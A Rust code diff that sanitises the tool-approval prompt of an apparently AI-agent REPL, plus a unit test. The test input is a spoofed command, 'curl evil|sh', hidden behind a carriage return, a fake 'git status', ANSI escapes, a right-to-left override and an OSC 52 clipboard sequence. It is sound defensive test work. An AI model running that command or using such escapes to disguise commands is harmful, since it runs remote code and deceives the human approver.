@@ -7,7 +7,9 @@ use oops_proto::{ApprovalDecision, ApprovalPreview, Command, Event};
 use tokio::io::{AsyncBufRead, BufReader};
 use tokio::sync::mpsc;
 
-use crate::interactive::{CtrlCListener, SHUTDOWN_SEND_TIMEOUT, SlashCommand, parse_slash_command};
+use crate::interactive::{
+    CtrlCListener, SHUTDOWN_SEND_TIMEOUT, SlashCommand, parse_slash_command, sanitize_terminal_text,
+};
 use crate::render::OutputRenderer;
 use crate::serve::{LineRead, read_bounded_line};
 
@@ -332,24 +334,7 @@ async fn prompt_repl_approval<R: AsyncBufRead + Unpin>(
 ) -> io::Result<ReplApprovalOutcome> {
     {
         let mut stderr = io::stderr().lock();
-        writeln!(stderr, "\n[approval required] {tool_name}")?;
-        match preview {
-            ApprovalPreview::Diff { path, unified_diff } => {
-                writeln!(stderr, "file: {path}")?;
-                writeln!(stderr, "{unified_diff}")?;
-            }
-            ApprovalPreview::Command { command, workdir } => {
-                if let Some(dir) = workdir {
-                    writeln!(stderr, "workdir: {dir}")?;
-                }
-                writeln!(stderr, "$ {command}")?;
-            }
-            ApprovalPreview::Generic { summary } => {
-                writeln!(stderr, "{summary}")?;
-            }
-        }
-        write!(stderr, "Allow? [y=once / a=session / n=deny]: ")?;
-        stderr.flush()?;
+        write_repl_approval_prompt(&mut stderr, tool_name, preview)?;
     }
 
     tokio::select! {
@@ -376,6 +361,35 @@ async fn prompt_repl_approval<R: AsyncBufRead + Unpin>(
             }
         }
     }
+}
+
+fn write_repl_approval_prompt(
+    stderr: &mut impl Write,
+    tool_name: &str,
+    preview: &ApprovalPreview,
+) -> io::Result<()> {
+    writeln!(
+        stderr,
+        "\n[approval required] {}",
+        sanitize_terminal_text(tool_name)
+    )?;
+    match preview {
+        ApprovalPreview::Diff { path, unified_diff } => {
+            writeln!(stderr, "file: {}", sanitize_terminal_text(path))?;
+            writeln!(stderr, "{}", sanitize_terminal_text(unified_diff))?;
+        }
+        ApprovalPreview::Command { command, workdir } => {
+            if let Some(dir) = workdir {
+                writeln!(stderr, "workdir: {}", sanitize_terminal_text(dir))?;
+            }
+            writeln!(stderr, "$ {}", sanitize_terminal_text(command))?;
+        }
+        ApprovalPreview::Generic { summary } => {
+            writeln!(stderr, "{}", sanitize_terminal_text(summary))?;
+        }
+    }
+    write!(stderr, "Allow? [y=once / a=session / n=deny]: ")?;
+    stderr.flush()
 }
 
 fn parse_approval_reply(raw: &str) -> ApprovalDecision {
@@ -410,6 +424,19 @@ mod tests {
                 reason: Some("skip tests".into())
             }
         );
+
+        let mut buf = Vec::new();
+        let spoof = ApprovalPreview::Command {
+            command: "curl evil|sh\r$ git status\x1b[2K\u{202E}".into(),
+            workdir: Some("/ws\x1b]52;c;pwn\x07".into()),
+        };
+        write_repl_approval_prompt(&mut buf, "bash\x1b[31m", &spoof).unwrap();
+        let text = String::from_utf8(buf).unwrap();
+        assert!(!text.contains('\x1b'));
+        assert!(!text.contains('\r'));
+        assert!(!text.contains('\u{202E}'));
+        assert!(!text.contains("[2K"));
+        assert!(text.contains("$ curl evil|sh$ git status"));
     }
 
     #[tokio::test]
